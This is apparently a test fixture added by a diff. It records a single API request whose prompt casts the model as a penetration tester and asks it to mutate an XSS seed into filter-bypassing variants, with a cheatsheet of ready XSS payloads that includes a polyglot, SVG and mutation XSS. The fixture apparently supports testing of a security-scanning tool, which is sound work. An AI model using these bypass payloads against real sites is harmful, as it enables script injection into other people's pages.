@@ -1,0 +1,26 @@
+[
+ {
+  "method": "POST",
+  "url": "https://api.anthropic.com/v1/messages",
+  "headers": {
+   "accept": "application/json",
+   "anthropic-version": "2023-06-01",
+   "connection": "keep-alive",
+   "content-type": "application/json",
+   "host": "api.anthropic.com",
+   "user-agent": "AsyncAnthropic",
+   "x-api-key": "sk-dummy-claude",
+   "x-stainless-arch": "<sdk>",
+   "x-stainless-async": "<sdk>",
+   "x-stainless-lang": "<sdk>",
+   "x-stainless-os": "<sdk>",
+   "x-stainless-package-version": "<sdk>",
+   "x-stainless-read-timeout": "90.0",
+   "x-stainless-retry-count": "0",
+   "x-stainless-runtime": "<sdk>",
+   "x-stainless-runtime-version": "<sdk>",
+   "x-stainless-timeout": "NOT_GIVEN"
+  },
+  "body": "{\"max_tokens\":1000,\"messages\":[{\"content\":\"You are a world-class web application penetration tester specialising in WAF/filter bypass.\\n\\nTake each SEED payload below and produce MUTATED variants that bypass naive defenses (URL/double-URL encoding, NULL-byte truncation, case toggling, comment insertion, backslash/slash tricks, alternate template/operator syntax). Keep the same injection intent.\\n\\nVuln type  : xss\\nField name : <untrusted_target_data source=\\\"dom\\\" origin=\\\"http://target.test/\\\" trust=\\\"untrusted-target\\\" trust_class=\\\"untrusted\\\" content_type=\\\"observation\\\" correlation_id=\\\"\\\" injection_detected=\\\"false\\\" injection_signals=\\\"\\\" injection_signals_discarded_count=\\\"0\\\" policy_override_blocked=\\\"true\\\">\\nq\\n</untrusted_target_data>\\nURL        : <untrusted_target_data source=\\\"http\\\" origin=\\\"http://target.test/\\\" trust=\\\"untrusted-target\\\" trust_class=\\\"untrusted\\\" content_type=\\\"observation\\\" correlation_id=\\\"\\\" injection_detected=\\\"false\\\" injection_signals=\\\"\\\" injection_signals_discarded_count=\\\"0\\\" policy_override_blocked=\\\"true\\\">\\nhttp://target.test/\\n</untrusted_target_data>\\n\\nTECHNIQUE CHEATSHEET — xss\\n\\nADVANCED XSS TECHNIQUES (use what the standard set missed):\\n• Attribute context: close the attribute first → \\\" onmouseover=\\\"alert(1)  or ' autofocus onfocus='alert(1)\\n• JS string context: break the string → '; alert(1); var x='\\n• Script context (no quotes needed): </script><script>alert(1)</script>\\n• Tag name alternatives: <details open ontoggle=alert(1)> <marquee onstart=alert(1)> <object data=javascript:alert(1)>\\n• Encoding bypasses: \\\\u003cscript\\\\u003e | \\\\x3cscript | &lt;script (check if decoded) | base64 in data:\\n• Case/space: <ScRiPt>alert(1)</sCrIpT> | <img/src=x/onerror=alert(1)>\\n• SVG: <svg><script>alert&#40;1&#41;</script> | <svg/onload=\\\\u0061lert(1)>\\n• XSS via URL: javascript:/*--></title></style></textarea></script><svg onload=alert(1)>\\n• Template literal: ${alert(1)} ← if inside JS template string\\n• Mutation XSS: <noscript><p title=\\\"</noscript><img src=x onerror=alert(1)>\\\">\\n• Polyglot: jaVasCript:/*-/*`/*\\\\`/*'/*\\\"/**/(/* */oNcliCk=alert() )//%0D%0A%0d%0a//</stYle/</titLe/</teXtarEa/</scRipt/--!>\\\\x3csVg/<sVg/oNloAd=alert()//>/\\n\\n\\nSEED PAYLOADS:\\n  <script>alert(1)</script>\\n\\nOUTPUT FORMAT — strictly:\\n<payloads>\\nmutated_payload_1\\nmutated_payload_2\\n</payloads>\\n\\nCRITICAL RULES:\\n• <payloads> must contain ONLY raw payloads — one per line\\n• NO numbering, NO bullets, NO backticks, NO prose\\n• Each line = one complete, ready-to-inject string (max 200 chars)\\n• Variants must DIFFER from the seeds\\n\",\"role\":\"user\"}],\"model\":\"claude-test\"}"
+ }
+]
